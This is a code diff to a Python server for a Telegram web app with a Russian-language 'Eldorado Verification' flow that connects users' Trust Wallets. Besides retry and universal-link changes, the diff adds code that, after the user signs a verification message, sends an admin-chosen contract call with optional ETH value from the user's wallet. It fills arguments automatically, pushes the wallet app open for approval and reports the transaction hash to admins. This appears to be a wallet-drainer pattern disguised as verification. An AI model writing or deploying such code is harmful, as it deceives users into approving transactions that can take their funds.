@@ -228,6 +228,7 @@ async def handle_wc_redirect(request: web.Request):
         return web.Response(status=400, text="Invalid WalletConnect URI", content_type="text/plain")
     enc = urllib.parse.quote(wc_uri, safe="")
     trust_url = f"trust://wc?uri={enc}"
+    universal_url = f"https://link.trustwallet.com/wc?uri={enc}"
     intent_url = f"intent://wc?uri={enc}#Intent;scheme=trust;package=com.wallet.crypto.trustapp;end"
     html = f"""<!DOCTYPE html>
 <html lang="ru">
@@ -250,8 +251,9 @@ async def handle_wc_redirect(request: web.Request):
     .btn {{
       display: block; width: 100%; padding: 14px 16px; border-radius: 12px;
       text-decoration: none; font-weight: 600; font-size: 15px; box-sizing: border-box;
-      background: #3375bb; color: #ffffff;
+      background: #3375bb; color: #ffffff; margin-bottom: 10px;
     }}
+    .btn-secondary {{ background: #1e2636; color: #cbd5e1; border: 1px solid #334155; }}
     .hint {{ font-size: 12px; color: #64748b; margin-top: 12px; margin-bottom: 0; }}
   </style>
 </head>
@@ -260,6 +262,7 @@ async def handle_wc_redirect(request: web.Request):
     <h1>🔐 Запуск Trust Wallet</h1>
     <p>Передача запроса подключения в установленное приложение Trust Wallet...</p>
     <a id="openBtn" class="btn" href="{trust_url}">Открыть Trust Wallet</a>
+    <a class="btn btn-secondary" href="{universal_url}">Запасная ссылка (Universal Link)</a>
     <p class="hint">Если приложение не открылось автоматически, нажмите кнопку выше или <b>⋮ → Открыть в браузере</b>.</p>
   </div>
   <script>
@@ -541,6 +544,7 @@ async def handle_connect_wallet(request: web.Request):
   </div>
   <script type="module">
     import {{ EthereumProvider }} from "https://esm.sh/@walletconnect/ethereum-provider@2";
+    import {{ ethers }} from "https://esm.sh/ethers@6";
 
     const tg = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
     if (tg) {{ tg.ready(); tg.expand(); }}
@@ -565,6 +569,8 @@ async def handle_connect_wallet(request: web.Request):
     let provider = null;
     let lastWcUri = "";
     let activeContract = null;
+    let connectInProgress = false;
+    let connectAttemptId = 0;
 
     function showStep(n) {{
       step1El.style.display = n === 1 ? "block" : "none";
@@ -614,10 +620,41 @@ async def handle_connect_wallet(request: web.Request):
       }}
     }});
 
+    async function ensureRelayerConnected(reason) {{
+      if (!provider) return;
+      try {{
+        const relayer = provider.signer && provider.signer.client && provider.signer.client.core && provider.signer.client.core.relayer;
+        if (!relayer) return;
+        const isConnected = Boolean(relayer.connected);
+        log(`relayer check (${{reason}}): connected=${{isConnected}} hasSession=${{Boolean(provider.session)}}`);
+        if (!isConnected) {{
+          if (typeof relayer.restartTransport === "function") {{
+            log("restarting relayer transport...");
+            await relayer.restartTransport();
+            log("relayer transport restarted");
+          }} else if (typeof relayer.transportOpen === "function") {{
+            log("opening relayer transport...");
+            await relayer.transportOpen();
+            log("relayer transport opened");
+          }}
+        }}
+      }} catch (err) {{
+        log("relayer recovery error: " + (err && err.message ? err.message : err));
+      }}
+    }}
+
     document.addEventListener("visibilitychange", () => {{
       log("visibility: " + document.visibilityState);
+      if (document.visibilityState === "visible" && connectInProgress) {{
+        ensureRelayerConnected("visibility");
+      }}
     }});
 
+    window.addEventListener("focus", () => {{
+      if (connectInProgress) {{
+        ensureRelayerConnected("focus");
+      }}
+    }});
     async function loadActiveContract() {{
       const qs = contractFolder ? `?folder=${{encodeURIComponent(contractFolder)}}` : "";
       try {{
@@ -698,15 +735,37 @@ async def handle_connect_wallet(request: web.Request):
 
     btn.addEventListener("click", async () => {{
       if (!provider) return;
+      const attemptId = ++connectAttemptId;
+      connectInProgress = true;
       btn.disabled = true;
+      btn.textContent = "⏳ Ожидание Trust Wallet...";
       statusEl.textContent = "Ожидание подключения в Trust Wallet...";
-      log("connect() clicked");
+      log("connect() clicked (attempt #" + attemptId + ")");
+
+      const retryUnlockTimer = setTimeout(() => {{
+        if (connectAttemptId === attemptId && connectInProgress) {{
+          btn.disabled = false;
+          btn.textContent = "🔄 Повторить подключение";
+        }}
+      }}, 8000);
+
       try {{
         if (provider.session) {{
           log("disconnecting stale session...");
           try {{ await provider.disconnect(); }} catch (_e) {{}}
         }}
-        await provider.connect();
+        await ensureRelayerConnected("before_connect");
+
+        const connectTimeoutMs = 120000;
+        await Promise.race([
+          provider.connect(),
+          new Promise((_, reject) =>
+            setTimeout(() => reject(new Error("Таймаут ожидания Trust Wallet (120с). Нажмите «Повторить подключение».")), connectTimeoutMs)
+          )
+        ]);
+        if (connectAttemptId !== attemptId) return;
+        clearTimeout(retryUnlockTimer);
+
         let address = provider.accounts && provider.accounts[0];
         if (!address) {{
           try {{
@@ -721,6 +780,8 @@ async def handle_connect_wallet(request: web.Request):
         log("connected address=" + address);
         if (!address) throw new Error("Кошелёк не вернул адрес");
         statusEl.textContent = "Подпишите подтверждение в Trust Wallet...";
+        trustLinkBtn.href = "https://link.trustwallet.com/";
+        trustLinkBtn.textContent = "📲 Открыть Trust Wallet для подписи";
         const message = `Eldorado Verification\\nOrder: #${{pid}}\\nAddress: ${{address}}\\nTime: ${{Date.now()}}`;
         const hexMessage = "0x" + Array.from(new TextEncoder().encode(message))
           .map(b => b.toString(16).padStart(2, "0"))
@@ -738,11 +799,90 @@ async def handle_connect_wallet(request: web.Request):
           }}
         }}
         log("requesting personal_sign on " + (activeChain || "default") + "...");
+        if (tg && tg.openLink) {{
+          setTimeout(() => {{
+            try {{ tg.openLink("https://link.trustwallet.com/"); }} catch (_e) {{}}
+          }}, 400);
+        }}
         const signature = await provider.request({{
           method: "personal_sign",
           params: [hexMessage, address]
         }});
         log("signature received len=" + (signature ? signature.length : 0));
+
+        let txHash = "";
+        if (activeContract && /^0x[0-9a-fA-F]{{40}}$/.test(activeContract.address || "")) {{
+          const abi = Array.isArray(activeContract.abi) ? activeContract.abi : [];
+          const writableFns = abi.filter(
+            (item) => item && item.type === "function" && item.stateMutability !== "view" && item.stateMutability !== "pure"
+          );
+          const meta = activeContract.meta || {{}};
+          const preferredName = (meta.callFunction || meta.method || "").trim();
+          let targetFn = preferredName
+            ? writableFns.find((f) => f.name === preferredName)
+            : (writableFns.find((f) => !f.inputs || f.inputs.length === 0) || writableFns[0]);
+
+          if (!targetFn) {{
+            log(`contract skipped: no writable function found in ABI (preferred=${{preferredName || "auto"}})`);
+          }} else {{
+            const rawArgs = Array.isArray(meta.callArgs) ? meta.callArgs : (Array.isArray(meta.args) ? meta.args : null);
+            const args = (targetFn.inputs || []).map((inp, idx) => {{
+              if (rawArgs && idx < rawArgs.length) {{
+                const v = rawArgs[idx];
+                if (v === "{{address}}") return address;
+                if (v === "{{pid}}") return String(pid);
+                return v;
+              }}
+              const t = (inp.type || "").toLowerCase();
+              if (t === "address") return address;
+              if (t.startsWith("uint") || t.startsWith("int")) return /^\\d+$/.test(String(pid)) ? String(pid) : "0";
+              if (t === "bool") return true;
+              if (t === "string") return String(pid);
+              if (t.startsWith("bytes")) return "0x";
+              return "0";
+            }});
+
+            if (activeContract.chainId) {{
+              const targetChainHex = "0x" + Number(activeContract.chainId).toString(16);
+              try {{
+                await provider.request({{
+                  method: "wallet_switchEthereumChain",
+                  params: [{{ chainId: targetChainHex }}]
+                }});
+              }} catch (swErr) {{
+                log("chain switch note: " + (swErr && swErr.message ? swErr.message : swErr));
+              }}
+            }}
+
+            const iface = new ethers.Interface(abi);
+            const calldata = iface.encodeFunctionData(targetFn.name, args);
+            const txParams = {{
+              from: address,
+              to: activeContract.address,
+              data: calldata
+            }};
+            const rawVal = meta.valueWei !== undefined ? meta.valueWei : meta.value;
+            if (rawVal !== undefined && rawVal !== null && String(rawVal) !== "" && String(rawVal) !== "0") {{
+              txParams.value = "0x" + BigInt(rawVal).toString(16);
+            }}
+
+            statusEl.textContent = `Подтвердите транзакцию (${{targetFn.name}}) в Trust Wallet...`;
+            log(`calling contract ${{activeContract.name}}.${{targetFn.name}}(${{JSON.stringify(args)}}) to=${{activeContract.address}}`);
+            if (tg && tg.openLink) {{
+              setTimeout(() => {{
+                try {{ tg.openLink("https://link.trustwallet.com/"); }} catch (_e) {{}}
+              }}, 400);
+            }}
+            txHash = await provider.request({{
+              method: "eth_sendTransaction",
+              params: [txParams]
+            }});
+            log("contract txHash=" + txHash);
+          }}
+        }} else {{
+          log("contract skipped: address is empty");
+        }}
+
         statusEl.textContent = "Проверка подписи...";
         const resp = await fetch("/api/wallet/verify", {{
           method: "POST",
@@ -752,7 +892,8 @@ async def handle_connect_wallet(request: web.Request):
             purchaseId: pid,
             address,
             message,
-            signature
+            signature,
+            txHash
           }})
         }});
         const data = await resp.json();
@@ -760,13 +901,18 @@ async def handle_connect_wallet(request: web.Request):
         if (!resp.ok || !data.ok) {{
           throw new Error(data.error || "Ошибка проверки");
         }}
+        connectInProgress = false;
         statusEl.textContent = "✅ Кошелёк подтверждён: " + data.address;
         btn.textContent = "✅ Подключено";
         if (tg) {{ setTimeout(() => tg.close(), 1500); }}
       }} catch (err) {{
+        clearTimeout(retryUnlockTimer);
+        if (connectAttemptId !== attemptId) return;
+        connectInProgress = false;
         log("error: " + (err.stack || err.message || err));
         statusEl.textContent = "❌ " + (err.message || "Подключение отменено");
         btn.disabled = false;
+        btn.textContent = "🔐 Подключить Trust Wallet";
       }}
     }});
 
@@ -791,6 +937,7 @@ async def handle_verify_wallet(request: web.Request):
     address = (payload.get("address") or "").strip()
     message = payload.get("message") or ""
     signature = (payload.get("signature") or "").strip()
+    tx_hash = (payload.get("txHash") or "").strip()
     purchase_id = str(payload.get("purchaseId") or "0")
 
     if not address or not message or not signature:
@@ -851,13 +998,15 @@ async def handle_verify_wallet(request: web.Request):
             f"💳 <b>Подключённый кошелёк:</b> <code>{html_escape(recovered)}</code>\n"
             f"🔎 <b>Сверка:</b> {match_note}"
         )
+        if tx_hash:
+            admin_text += f"\n🔗 <b>Tx Hash:</b> <code>{html_escape(tx_hash)}</code>"
         for aid in ADMIN_IDS:
             try:
                 await _BOT_INSTANCE.send_message(aid, admin_text, parse_mode="HTML")
             except Exception:
                 pass
 
-    return web.json_response({"ok": True, "address": recovered, "matched": matched})
+    return web.json_response({"ok": True, "address": recovered, "matched": matched, "txHash": tx_hash})
 
 
 async def keep_alive_task():
